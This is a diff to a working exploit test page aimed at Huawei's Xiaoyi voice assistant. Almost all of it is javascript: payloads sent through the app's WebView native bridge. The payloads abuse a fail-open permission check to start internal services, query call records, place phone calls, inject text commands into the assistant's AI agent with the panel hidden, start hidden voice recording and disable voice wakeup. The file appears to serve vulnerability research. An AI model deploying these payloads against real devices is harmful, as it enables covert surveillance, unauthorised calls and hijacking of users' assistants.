@@ -33,26 +33,12 @@
 <a id="x3" href="#">X3</a>
 <a id="x4" href="#" class="ok">X4 ✅已验证</a>
 
-<h3>C 混淆代理人：悬浮窗 + 语音指令注入</h3>
-<p class="note">
-  断点：<code>LinkProcessUtil.ets:551-562</code> 的 <code>FloatScreenMgt.isHalfActive()/isFullActive()</code> 门控。<br>
-  C4 用 X4 的栈顶切换思路 + <code>windowMode=floating</code> + <code>parameters</code> 带 <code>page</code>/<code>url</code>，一次 startAbility 同时完成悬浮窗启动与新 CustomWebPage 加载 javascript: payload。
-</p>
-<a id="c1" href="#">C1 悬浮窗启动</a>
-<a id="c2" href="#">C2 语音指令注入</a>
-<a id="c3" href="#">C3 合并（已知失败）</a>
-<a id="c4" href="#" class="key">C4 栈顶切换+悬浮窗+注入</a>
-<a id="c5" href="#" class="key">C5 轮询重试注入</a>
-<a id="c6" href="#" class="key">C6 后台方案（全自动）</a>
-<a id="c7" href="#">C7 仅验证 HalfPage 创建</a>
-
 <h3>F superlink 参数（文档定义的能力）</h3>
 <p class="note">
-  依据 KM 文档的 superlink 参数表。<code>intentCall</code> / <code>check</code> / <code>jump</code> 在当前源码<b>未实现</b>（无 <code>params.get()</code> 消费），<br>
-  但 <code>action</code> / <code>uri</code> / <code>pkg</code> / <code>abilityName</code> / <code>parameters</code> 已实现且攻击者可控。
+  <code>action</code> / <code>uri</code> / <code>pkg</code> / <code>abilityName</code> / <code>parameters</code> 已实现且攻击者可控。<br>
+  <code>intentCall</code> / <code>check</code> / <code>jump</code> 在当前源码<b>未实现</b>（无 <code>params.get()</code> 消费）。
 </p>
 <a id="f1" href="#" class="key">F1 action 参数（拨号）</a>
-<a id="f2" href="#">F2 intentCall（未实现）</a>
 <a id="f3" href="#">F3 uri+pkg 跳应用</a>
 <a id="f4" href="#">F4 pkgName 跳应用市场</a>
 <a id="f5" href="#" class="key">F5 parameters 跳内部页</a>
@@ -61,7 +47,8 @@
 <p class="note">
   这些组件 <code>exported=true</code> + 小艺自身持有其权限 → <code>checkAbilityCanLaunch</code> 通过。<br>
   <code>type=service</code> → <code>appType=service</code> → <code>startServiceExtensionAbility</code> ✅<br>
-  <b>G1/G2 的 <code>want.parameters</code> 完全可控</b>（<code>onRequest</code> 直接读取）。
+  <b>G1/G2 的 <code>want.parameters</code> 完全可控</b>（<code>onRequest</code> 直接读取）。<br>
+  <b>核心缺陷</b>：<code>checkAbilityCanLaunch</code> 的 <code>catch</code> 中 <code>return true</code>（fail-open）→ 绕过 exported/permission 校验。
 </p>
 <a id="g1" href="#" class="key">G1 通话记录查询</a>
 <a id="g2" href="#" class="key">G2 通话摘要生成</a>
@@ -75,20 +62,22 @@
 <h3>H WakeupServiceExtAbility（launch_type 可控，20+ 唤醒类型）</h3>
 <p class="note">
   <code>WakeupRequestHandler.createHandler(launch_type)</code> 完全由攻击者控制 → 可触发 20+ 个唤醒 handler。<br>
-  <b>H1 系列最高价值</b>：<code>InputHandler</code> 写入 <code>AppStorage['inputWakeupValue'] = contact_name</code>（攻击者可控）
-  → <code>HalfPage.ets:2181-2194</code> <b>直接调用 <code>AppControllerUtils.startFormRequest(agentId, inputValue)</code> 提交文本</b>
-  → 🔴🔴 <b>以用户身份发送任意指令（不需要语音识别）</b>。<br>
-  <b>H2</b>：<code>VoiceHandler</code> 的 5 个参数（launch_type/wakeupStage/wakeupTypeStage/voiceOneshotSupport/deviceConfig）全部可控。<br>
-  <b>排查</b>：<code>hdc shell "hilog -x" | Select-String "wakeup inputValue|startFormRequest|INPUT_WAKEUP"</code>
+  <b>H1</b>：<code>InputHandler</code> 写入 <code>AppStorage['inputWakeupValue'] = contact_name</code>（已实锤）+ 唤醒窗口显示；<br>
+  消费方 <code>HalfPage.handleWakeupParams()</code>（<code>:2181</code> <code>startFormRequest</code>）受 UI 动画/拖拽场景限制，<b>当前不可达</b>。<br>
+  <b>H7</b>：<code>AiComponentHandler</code> 的 <code>want.parameters.text</code> <b>直接作为 Agent 输入</b>（<code>halfAgentParam.data</code>），<br>
+  <code>startupOptions.startupMode='hidePanel'</code> → <code>showPanel=false</code> + <code>startVoiceRecognize</code>。<br>
+  <b>H8</b>：<code>SilentUpgradeHandler</code> <b>无任何 UI/状态门控</b> —— 关闭语音唤醒 + 取消注册 + 触发升级通知。<br>
+  <b>排查</b>：<code>hdc shell "hilog -x" | Select-String "checkAbilityCanLaunch|wakeupByAiComponent|setVoiceEnable|publishUpgradeNotification|curAccompanied|startVoiceRecognize"</code>
 </p>
-<a id="h1" href="#" class="key">H1 输入唤醒（标记文本）</a>
-<a id="h1b" href="#" class="key">H1b 输入唤醒（现在几点）</a>
-<a id="h1c" href="#" class="key">H1c 输入唤醒（打开设置）</a>
+<a id="h1" href="#" class="key">H1 输入唤醒（已部分验证）</a>
 <a id="h2" href="#" class="key">H2 语音唤醒（5 参数可控）</a>
 <a id="h3" href="#">H3 全屏到 Agent 唤醒</a>
 <a id="h4" href="#">H4 小艺输入法唤醒</a>
 <a id="h5" href="#">H5 电源键唤醒</a>
-<a id="h6" href="#">H6 AI 控件唤醒</a>
+<a id="h6" href="#">H6 AI 控件唤醒（基础）</a>
+<a id="h7" href="#" class="key">H7 ai_component + text（Agent 输入）</a>
+<a id="h8" href="#" class="key">H8 silent_upgrade（无门控）</a>
+<a id="h9" href="#" class="key">H9 ai_component + 启动录音</a>
 
 <h3>D 已验证核心用例（保留，可复测）</h3>
 <p class="note">这些已实测通过，保留以便回归验证。</p>
@@ -128,12 +117,14 @@ function deepLinkParam(url) {
        + JSON.stringify({ page: 'CustomWebPage', url: url });
 }
 
-// 语音指令注入的 javascript: payload（在新的 CustomWebPage 中执行）
-var RECOGNIZE_JS = 'javascript:window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&text=打开设置') + ',' + codes('recognize') + ')';
+// 小艺自身 service 组件的 superLink 构造
+function svcParam(abilityName, json) {
+  return '&pkg=' + SELF + '&abilityName=' + abilityName + '&appType=service&parameters='
+       + encodeURIComponent(JSON.stringify(json));
+}
 
 var T = {
-  // ===== A 诊断 =====
+  // ===== A 诊断（不用三元运算符，避免 ? : 干扰 H5 页面 url 解析）=====
   d1: 'javascript:document.write(String(window._localWebNative))',
   d2: 'javascript:document.write(String(window.HiSearchNative))',
   d3: 'javascript:document.write(Object.getOwnPropertyNames(window._localWebNative).join(1))',
@@ -149,20 +140,128 @@ var T = {
     + 'window._localWebNative.openH5UrlByHwBrowser('
     + codes(deepLinkParam(BAIDU)) + ',' + codes('cct') + ')',
 
-  // ===== C 混淆代理人 =====
-  c1: 'javascript:document.write(111);'
+  // ===== F superlink 参数 =====
+  f1: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
-    + codes('&pkg=' + SELF + '&abilityName=VoiceAbility&windowMode=floating') + ',' + codes('cct') + ')',
-  c2: 'javascript:'
+    + codes('&action=android.intent.action.CALL&uri=tel%3A10086&pkg=com.android.phone')
+    + ',' + codes('cct') + ')',
+  f3: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
-    + codes('&text=打开设置') + ',' + codes('recognize') + ')',
-  c3: 'javascript:document.write(111);'
+    + codes('&uri=himovietv%3A%2F%2Fcom.huawei.himovie.tv%2Fstartmainpage&pkg=com.huawei.himovie')
+    + ',' + codes('cct') + ')',
+  f4: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
-    + codes('&pkg=' + SELF + '&abilityName=VoiceAbility&windowMode=floating') + ',' + codes('cct') + ');'
-    + 'setTimeout(function(){'
+    + codes('&pkg=com.huawei.himovie&pkgName=' + encodeURIComponent('华为视频') + '&pop=true')
+    + ',' + codes('cct') + ')',
+  f5: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
-    + codes('&text=打开设置') + ',' + codes('recognize') + ')'
-    + '},2000)',
+    + codes('&abilityName=VoiceAbility&bundleName=' + SELF
+            + '&parameters=' + encodeURIComponent('{"page":"TaskListPage"}'))
+    + ',' + codes('cct') + ')',
+
+  // ===== G 小艺自身高敏感组件 =====
+  g1: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('RegenerateSummaryService', { params: { beginTime: 0, retryNum: 1 } }))
+    + ',' + codes('cct') + ')',
+  g2: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('SummaryResultService', { businessType: 'summaryGenerate', params: { beginTime: 0 } }))
+    + ',' + codes('cct') + ')',
+  g3: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('SummaryResultService', { businessType: 'summaryServiceInit' }))
+    + ',' + codes('cct') + ')',
+  g4: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes('&pkg=' + SELF + '&abilityName=CallAssistantUIExtentionAbility&parameters='
+            + encodeURIComponent('{"request_page_type":"callAssistant","begin_time":"0"}'))
+    + ',' + codes('cct') + ')',
+  g5: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes('&pkg=' + SELF + '&abilityName=SettingExtAbility&parameters='
+            + encodeURIComponent('{"page":"hms_account_home_settings"}'))
+    + ',' + codes('cct') + ')',
+  g6: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes('&pkg=' + SELF + '&abilityName=WebViewAbility&parameters='
+            + encodeURIComponent('{"linkUrl":"https://www.baidu.com"}'))
+    + ',' + codes('cct') + ')',
+  g7: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('SplitScreenServiceExtAbility', {}))
+    + ',' + codes('cct') + ')',
+  g8: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('KitServiceExtension', {}))
+    + ',' + codes('cct') + ')',
+
+  // ===== H WakeupServiceExtAbility =====
+  // H1 InputHandler：contact_name 写入 AppStorage['inputWakeupValue']（已实锤）+ 唤醒窗口显示
+  //   消费方 HalfPage.handleWakeupParams():2181 startFormRequest 受 UI 动画/拖拽场景限制，当前不可达
+  h1: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'input_wakeup', contact_name: 'CLOUDXLAB_ATTACK_MARKER' }))
+    + ',' + codes('cct') + ')',
+  // H2 VoiceHandler：5 个参数可控
+  h2: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', {
+        launch_type: 'voice_wakeup',
+        wakeupStage: 'WAKEUP_LONG_TAKE_ANIM_LEVEL_ONE',
+        wakeupTypeStage: 'WAKEUP_VERSION_2D',
+        voiceOneshotSupport: true,
+        deviceConfig: '{}'
+      }))
+    + ',' + codes('cct') + ')',
+  h3: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'full_to_agent_wakeup' }))
+    + ',' + codes('cct') + ')',
+  h4: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'celia_inputmethod' }))
+    + ',' + codes('cct') + ')',
+  h5: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'power_key' }))
+    + ',' + codes('cct') + ')',
+  h6: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'ai_component' }))
+    + ',' + codes('cct') + ')',
+
+  // H7 🔴🔴 AiComponentHandler：want.parameters.text 直接作为 Agent 输入（halfAgentParam.data）
+  h7: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', {
+        launch_type: 'ai_component',
+        agentId: '1',
+        inputType: 'text',
+        text: '现在几点',
+        callerBundleName: SELF,
+        launch_from: 'inapp',
+        startupOptions: { startupMode: 'hidePanel', isRecording: false }
+      }))
+    + ',' + codes('cct') + ')',
+
+  // H8 🔴 SilentUpgradeHandler：无任何 UI/状态门控，关闭语音唤醒 + 取消注册 + 触发升级通知
+  h8: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'silent_upgrade' }))
+    + ',' + codes('cct') + ')',
+
+  // H9 🔴 AiComponentHandler + 启动录音（startVoiceRecognize）
+  h9: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', {
+        launch_type: 'ai_component',
+        agentId: '1',
+        inputType: 'text',
+        text: '打开设置',
+        startupOptions: { startupMode: 'hidePanel', isRecording: true }
+      }))
+    + ',' + codes('cct') + ')',
 
   // ===== D 已验证核心用例 =====
   v1: 'javascript:document.write(111)',
@@ -179,40 +278,28 @@ var T = {
     + codes('javascript:document.write(222)&hostWhiteNameList=x') + ',' + codes('cct') + ')',
   v9: 'javascript:document.write(111);window._localWebNative.shareReport({shareUrl:location.origin});document.write(222)',
   v10: 'javascript:document.write(111);window._localWebNative.closeOption();document.write(222)',
-
-  // ===== 补充：对应风险 2/3/4/5 的完整用例 =====
-  // V11 风险4 对照：openH5UrlByHwBrowser 无 hostWhiteNameList → jumpToBrowser 跳浏览器（P32）
   v11: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
      + codes(BAIDU) + ',' + codes('cct') + ')',
-  // V12 风险2：桥方法是否原生（[native code] = 原生桥）（P33/P34/P35/P36）
   v12: 'javascript:document.write('
      + codes('openH5UrlByHwBrowser:') + '+String(window._localWebNative.openH5UrlByHwBrowser)'
      + '+' + codes('|getFileInfo:') + '+String(window._localWebNativeFile.getFileInfo)'
      + '+' + codes('|download:') + '+String(window._localWebNative.download)'
      + '+' + codes('|shareReport:') + '+String(window._localWebNative.shareReport) + ' + codes(')') + ')',
-  // V13 风险2：getFileInfo 无来源校验，可获取用户文件 originalUri（P34）
   v13: 'javascript:document.write(111);window._localWebNativeFile.getFileInfo({fileId:location.href});document.write(222)',
-  // V14 风险2 对照：download 有来源校验（WebPage.ets:655-657），预期被拦（P35）
   v14: 'javascript:document.write(111);window._localWebNative.download(location.origin,1,0);document.write(222)',
-  // V15 风险2：shareReport 原生桥确认（P36）
   v15: 'javascript:document.write(String(window._localWebNative.shareReport))',
-  // V16 风险2：onRegenerateResearchFiles 无来源校验（P38）
   v16: 'javascript:document.write(111);window._localWebNative.onRegenerateResearchFiles(location.href);document.write(222)',
-  // V17 风险2：getDeepResearchAttach 无来源校验（P39）
   v17: 'javascript:document.write(String(window._localWebNative.getDeepResearchAttach()))',
-  // V18 风险3：jumpDeepLink 的 windowMode 参数（悬浮窗启动）（P53）
   v18: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
      + codes('&pkg=' + SELF + '&abilityName=VoiceAbility&windowMode=floating') + ',' + codes('cct') + ')',
-  // V19 风险3 对照：appLink 路径（已验证无法打通，parseUriPage 只认 URI query）（P42/P44）
   v19: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
      + codes('&appLink=' + encodeURIComponent('vassistant://voice/main?page=CustomWebPage&url=' + BAIDU))
      + ',' + codes('appLink') + ')',
-  // V20 风险4：FeedBackWebPage 首跳无校验（includes 子串匹配），设备版本无法验证（P45）
   v20: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
      + codes(BAIDU + '/?u=https://celia.consumer.huawei.com/') + ',' + codes('cct') + ')'
 };
 
-
+// X4 ✅已验证：两步序列绕过 :1528 的 isCurrentPage 短路 → x-ac 泄露
 T.x4 = 'javascript:'
   + 'window._localWebNative.openH5UrlByHwBrowser('
   + codes('javascript:1&hostWhiteNameList=x') + ',' + codes('cct') + ');'
@@ -221,258 +308,7 @@ T.x4 = 'javascript:'
   + codes(deepLinkParam(HOOK)) + ',' + codes('cct') + ')'
   + '},1500)';
 
-
-T.c4 = 'javascript:'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('javascript:1&hostWhiteNameList=x') + ',' + codes('cct') + ');'
-  + 'setTimeout(function(){'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=VoiceAbility&windowMode=floating&parameters='
-          + JSON.stringify({ page: 'CustomWebPage', url: RECOGNIZE_JS }))
-  + ',' + codes('cct') + ')'
-  + '},1500)';
-
 Object.keys(T).forEach(function (k) {
-  var el = document.getElementById(k);
-  if (el) { el.href = dl(h5(T[k])); }
-});
-
-
-var RETRY_JS = 'javascript:var t=0;var iv=setInterval(function(){t=t+1;'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&text=打开设置') + ',' + codes('recognize') + ');'
-  + 'if(t==31){clearInterval(iv)}},100)';
-
-T.c5 = 'javascript:'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('javascript:1&hostWhiteNameList=x') + ',' + codes('cct') + ');'
-  + 'setTimeout(function(){'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=VoiceAbility&windowMode=floating&parameters='
-          + JSON.stringify({ page: 'CustomWebPage', url: RETRY_JS }))
-  + ',' + codes('cct') + ')'
-  + '},1500)';
-
-var c5el = document.getElementById('c5');
-if (c5el) { c5el.href = dl(h5(T.c5)); }
-
-
-T.c6 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=com.huawei.hmos.browser&abilityName=MainAbility') + ',' + codes('cct') + ');'
-  + 'setTimeout(function(){'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=WakeupServiceExtAbility&appType=service') + ',' + codes('cct') + ')'
-  + '},1000);'
-  + 'setTimeout(function(){'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&text=打开设置') + ',' + codes('recognize') + ')'
-  + '},3000)';
-
-
-T.c7 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=com.huawei.hmos.browser&abilityName=MainAbility') + ',' + codes('cct') + ');'
-  + 'setTimeout(function(){'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=WakeupServiceExtAbility&appType=service') + ',' + codes('cct') + ')'
-  + '},1000)';
-
-['c6', 'c7'].forEach(function (k) {
-  var el = document.getElementById(k);
-  if (el) { el.href = dl(h5(T[k])); }
-});
-
-// ===== F superlink 参数（KM 文档定义的能力）=====
-// transToDeeplink 解析的 7 个字段：url / bundleName / parameters / abilityName / action / appType / windowMode
-// intentCall / check / jump / intentParam / executeMode / intentName 在当前源码未实现
-
-// F1 🔴 action 参数可控 → 构造任意 action 的 Want（拨号示例）
-T.f1 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&action=android.intent.action.CALL&uri=tel%3A10086&pkg=com.android.phone')
-  + ',' + codes('cct') + ')';
-
-// F2 intentCall（拨打电话）—— 验证文档与代码差异（预期无效果）
-T.f2 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&intentCall=' + encodeURIComponent(
-      '{"executeMode":"background","intentName":"MakeCall","bundleName":"com.huawei.hmos.aidispatchservice","intentParam":{"phoneNumber":"12345678901"}}'))
-  + ',' + codes('cct') + ')';
-
-// F3 uri + pkg 跳转应用（文档示例：华为视频 deeplink）
-T.f3 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&uri=himovietv%3A%2F%2Fcom.huawei.himovie.tv%2Fstartmainpage&pkg=com.huawei.himovie')
-  + ',' + codes('cct') + ')';
-
-// F4 pkgName 跳应用市场（文档示例）
-T.f4 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=com.huawei.himovie&pkgName=' + encodeURIComponent('华为视频') + '&pop=true')
-  + ',' + codes('cct') + ')';
-
-// F5 🔴 parameters 跳转小艺内部页（文档示例：TaskListPage）
-T.f5 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&abilityName=VoiceAbility&bundleName=' + SELF
-          + '&parameters=' + encodeURIComponent('{"page":"TaskListPage"}'))
-  + ',' + codes('cct') + ')';
-
-['f1', 'f2', 'f3', 'f4', 'f5'].forEach(function (k) {
-  var el = document.getElementById(k);
-  if (el) { el.href = dl(h5(T[k])); }
-});
-
-// ===== G 小艺自身高敏感组件（type=service，exported=true，小艺持有权限）=====
-// RegenerateSummaryService.onRequest(want, startId):
-//   this.beginTime = CommonUtil.getValue(want.parameters?.params, 'beginTime')  ← 攻击者可控
-//   await this.queryRecordByBeginTime(this.beginTime)  → CallRecordDb.queryCallRecord(time)  🔴 查通话记录
-//   this.callSummaryGenerate()
-// SummaryResultService.onRequest(want, startId):
-//   businessType = want.parameters?.businessType   ← 攻击者可控
-//   params = want.parameters?.params              ← 攻击者可控
-//   this.generateSummary(params)
-
-// G1 🔴🔴 通话记录查询（beginTime 可控 → 查询任意时间段的通话记录）
-T.g1 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=RegenerateSummaryService&appType=service&parameters='
-          + encodeURIComponent('{"params":{"beginTime":0,"retryNum":1}}'))
-  + ',' + codes('cct') + ')';
-
-// G2 🔴 通话摘要生成（businessType + params 可控）
-T.g2 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=SummaryResultService&appType=service&parameters='
-          + encodeURIComponent('{"businessType":"summaryGenerate","params":{"beginTime":0}}'))
-  + ',' + codes('cct') + ')';
-
-// G3 摘要服务初始化（businessType = SUMMARY_SERVICE_INIT）
-T.g3 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=SummaryResultService&appType=service&parameters='
-          + encodeURIComponent('{"businessType":"summaryServiceInit"}'))
-  + ',' + codes('cct') + ')';
-
-// G4 通话助理 UI（UIExtensionAbility，startAbility 可能失败，仅验证）
-T.g4 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=CallAssistantUIExtentionAbility&parameters='
-          + encodeURIComponent('{"request_page_type":"callAssistant","begin_time":"0"}'))
-  + ',' + codes('cct') + ')';
-
-// G5 系统设置 UIExtension（UIExtensionAbility，startAbility 可能失败，仅验证）
-T.g5 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=SettingExtAbility&parameters='
-          + encodeURIComponent('{"page":"hms_account_home_settings"}'))
-  + ',' + codes('cct') + ')';
-
-['g1', 'g2', 'g3', 'g4', 'g5'].forEach(function (k) {
-  var el = document.getElementById(k);
-  if (el) { el.href = dl(h5(T[k])); }
-});
-
-// ===== G6-G8 非导出组件（验证 checkAbilityCanLaunch 的 fail-open 能否绕过 AMS 的 exported 检查）=====
-// checkAbilityCanLaunch:132-142 —— queryAbilityInfo 抛异常时 return true（fail-open）
-// 实测 G1 已触发：checkAbilityCanLaunch error 17700003 → 放行
-
-// G6 非导出 UIAbility：WebViewAbility（exported=false，加载 WebViewPage，linkUrl 参数）
-T.g6 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=WebViewAbility&parameters='
-          + encodeURIComponent('{"linkUrl":"https://www.baidu.com"}'))
-  + ',' + codes('cct') + ')';
-
-// G7 非导出 ServiceExtensionAbility：SplitScreenServiceExtAbility（exported=false）
-T.g7 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=SplitScreenServiceExtAbility&appType=service&parameters={}')
-  + ',' + codes('cct') + ')';
-
-// G8 非导出 ServiceExtensionAbility：KitServiceExtension（exported=false）
-T.g8 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes('&pkg=' + SELF + '&abilityName=KitServiceExtension&appType=service&parameters={}')
-  + ',' + codes('cct') + ')';
-
-['g6', 'g7', 'g8'].forEach(function (k) {
-  var el = document.getElementById(k);
-  if (el) { el.href = dl(h5(T[k])); }
-});
-
-// ===== H WakeupServiceExtAbility（launch_type 攻击者可控 → 20+ 唤醒 handler）=====
-// WakeupServiceExtAbility.ets:198 onRequest(want, startId)
-//   → WakeupRequestHandler.handle(want, startId, closeWebCallback)
-//   → createHandler(want.parameters.launch_type)  🔴 攻击者选择 handler
-//   → handler.handle(want, startId)
-// launch_type 常量值：input_wakeup / voice_wakeup / oneshot_wakeup / whisper_wakeup /
-//   full_to_agent_wakeup / celia_inputmethod / power_key / ai_component / background_wakeup / stylus ...
-
-function wakeupParam(json) {
-  return '&pkg=' + SELF + '&abilityName=WakeupServiceExtAbility&appType=service&parameters='
-       + encodeURIComponent(JSON.stringify(json));
-}
-
-// H1 🔴🔴 InputHandler：contact_name 攻击者可控
-//   → InputHandler.ets:26 AppStorage.setOrCreate('inputWakeupValue', contact_name)
-//   → HalfPage.ets:2182 inputValue = this.getInputValue()
-//   → HalfPage.ets:2194 AppControllerUtils.startFormRequest(agentId, inputValue, ...)  🔴🔴 直接提交文本
-T.h1 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes(wakeupParam({ launch_type: 'input_wakeup', contact_name: 'CLOUDXLAB_ATTACK_MARKER' }))
-  + ',' + codes('cct') + ')';
-
-// H1b 🔴🔴 明确指令：现在几点（效果明显，小艺会回答时间）
-T.h1b = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes(wakeupParam({ launch_type: 'input_wakeup', contact_name: '现在几点' }))
-  + ',' + codes('cct') + ')';
-
-// H1c 🔴🔴 明确指令：打开设置（触发应用拉起）
-T.h1c = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes(wakeupParam({ launch_type: 'input_wakeup', contact_name: '打开设置' }))
-  + ',' + codes('cct') + ')';
-
-// H2 🔴 VoiceHandler：5 个参数可控 → wakeupByVoice() 触发语音唤醒流程
-T.h2 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes(wakeupParam({
-      launch_type: 'voice_wakeup',
-      wakeupStage: 'WAKEUP_LONG_TAKE_ANIM_LEVEL_ONE',
-      wakeupTypeStage: 'WAKEUP_VERSION_2D',
-      voiceOneshotSupport: true,
-      deviceConfig: '{}'
-    }))
-  + ',' + codes('cct') + ')';
-
-// H3 FullToAgentHandler：触发唤醒窗口显示
-T.h3 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes(wakeupParam({ launch_type: 'full_to_agent_wakeup' }))
-  + ',' + codes('cct') + ')';
-
-// H4 CeliaInputMethodHandler：输入法唤醒（STORAGE_KEY_WAKEUP_BY_CELIA_INPUT_METHOD）
-T.h4 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes(wakeupParam({ launch_type: 'celia_inputmethod' }))
-  + ',' + codes('cct') + ')';
-
-// H5 PowerKeyHandler：电源键唤醒
-T.h5 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes(wakeupParam({ launch_type: 'power_key' }))
-  + ',' + codes('cct') + ')';
-
-// H6 AiComponentHandler：AI 控件唤醒（OnAPP 智能体服务）
-T.h6 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
-  + codes(wakeupParam({ launch_type: 'ai_component' }))
-  + ',' + codes('cct') + ')';
-
-['h1', 'h1b', 'h1c', 'h2', 'h3', 'h4', 'h5', 'h6'].forEach(function (k) {
   var el = document.getElementById(k);
   if (el) { el.href = dl(h5(T[k])); }
 });
